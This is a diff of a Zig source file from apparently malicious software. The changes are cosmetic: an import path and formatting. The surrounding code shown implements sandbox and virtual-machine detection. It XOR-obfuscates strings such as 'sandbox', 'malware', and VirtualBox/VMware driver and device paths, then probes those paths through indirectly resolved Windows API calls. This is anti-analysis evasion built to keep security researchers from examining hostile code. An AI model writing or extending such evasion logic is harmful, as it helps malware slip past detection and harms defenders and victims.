@@ -1,6 +1,6 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const resolver = @import("../api/resolver.zig");
+const resolver = @import("../resolver.zig");
 const defs = @import("../definitions/definitions.zig");
 const xor = @import("../storage/crypto.zig");
 const dbg = common.dbg;
@@ -18,7 +18,7 @@ pub fn verify_env() bool {
         const s_sb = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("sandbox"), 0x43);
         const s_vi = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("virus"), 0x43);
         const s_mw = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("malware"), 0x43);
-        
+
         var b_sb: [16]u16 = undefined;
         var b_vi: [16]u16 = undefined;
         var b_mw: [16]u16 = undefined;
@@ -185,10 +185,10 @@ pub fn sandbox_check() bool {
     const s_d2 = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("C:\\windows\\System32\\Drivers\\VBoxGuest.sys"), 0x47);
     const s_d3 = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("C:\\windows\\System32\\Drivers\\vmmouse.sys"), 0x47);
     const s_d4 = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("C:\\windows\\System32\\Drivers\\vmmemctl.sys"), 0x47);
-    
+
     var b_path: [128]u16 = undefined;
-    
-    inline for (.{s_d1, s_d2, s_d3, s_d4}) |s| {
+
+    inline for (.{ s_d1, s_d2, s_d3, s_d4 }) |s| {
         const h = pCF(xor.deobf(s.len, s, 0x47, &b_path), 0x80000000, 1 | 2 | 4, null, 3, 0, null);
         if (h != @as(common.windows.HANDLE, @ptrFromInt(0xFFFFFFFFFFFFFFFF))) {
             _ = pCH(h);
@@ -200,8 +200,8 @@ pub fn sandbox_check() bool {
     // 4. VM Communication Channels (Specific to Guest execution)
     const s_c1 = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("\\\\.\\VBoxGuest"), 0x48);
     const s_c2 = comptime xor.obf_xor(std.unicode.utf8ToUtf16LeStringLiteral("\\\\.\\pipe\\VBoxGuestAdditions"), 0x48);
-    
-    inline for (.{s_c1, s_c2}) |s| {
+
+    inline for (.{ s_c1, s_c2 }) |s| {
         const h = pCF(xor.deobf(s.len, s, 0x48, &b_path), 0x80000000, 1 | 2 | 4, null, 3, 0, null);
         if (h != @as(common.windows.HANDLE, @ptrFromInt(0xFFFFFFFFFFFFFFFF))) {
             _ = pCH(h);
